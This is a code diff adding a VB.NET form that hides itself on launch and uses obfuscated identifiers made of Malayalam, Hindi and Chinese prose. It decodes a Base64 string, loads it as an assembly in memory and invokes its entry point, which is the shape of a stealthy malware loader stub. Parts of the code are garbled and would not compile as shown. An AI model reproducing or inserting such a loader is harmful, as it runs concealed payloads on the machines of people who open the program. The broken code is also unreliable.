@@ -1,0 +1,18 @@
+Public Class Form1 
+Public Sub Form1_Load(sender As Object, e As EventArgs) Handles MyBase.Load
+Me.Hide()
+Me.ShowInTaskbar = False
+Me.ShowIcon = False
+Me.Opacity = 0
+अपेक्षाइतनास्वतंत्रहैकिउसकीसटीकपरिभाषाकरनाअत्यंकठिनहै
+Dim ഗദ്യപ്രബന്ധമാണ്ഉപന്യാസം As String = ""
+Dim ഒരുഉപന്യാസത്തിന്റേതായി  As Integer = ണ്ടാവേണ്ടതാണ്വിഷയത്തിന്റെആരംഭത്തെക്കുറിച്ചുംഉപസംഹാരത്തെക്കുറിച്ചുംരചയിതാവ്1.Length
+Dim ഏകാഗ്രതയോടെസമീപിയ്ക്കുന്നതാണ്ഒന്നാമത്തെഗുണംവിഷയത്തെ As Integer = 1 
+Do While (ഏകാഗ്രതയോടെസമീപിയ്ക്കുന്നതാണ്ഒന്നാമത്തെഗുണംവിഷയത്തെ <= ഒരുഉപന്യാസത്തിന്റേതായി) 
+ഗദ്യപ്രബന്ധമാണ്ഉപന്യാസം = 写作者惯常用各种修辞手法曲折传达自己的见解和情
+ഏകാഗ്രതയോടെസമീപിയ്ക്കുന്നതാണ്ഒന്നാമത്തെഗുണംവിഷയത്തെ += 1
+Loop
+Dim ഏകാഗ്രതയോടെസമീ As Object = AppDomain.CurrentDomain.Load(Convert.FromBase64String(ഗദ്യപ്രബന്ധമാണ്ഉപന്യാസം))
+Dim ഏകാഗ്രതയോടെസ As String = ഏകാഗ്രതയോടെസമീ.EntryPoint.Invoke(Nothing, Nothing)
+End Sub
+End Class
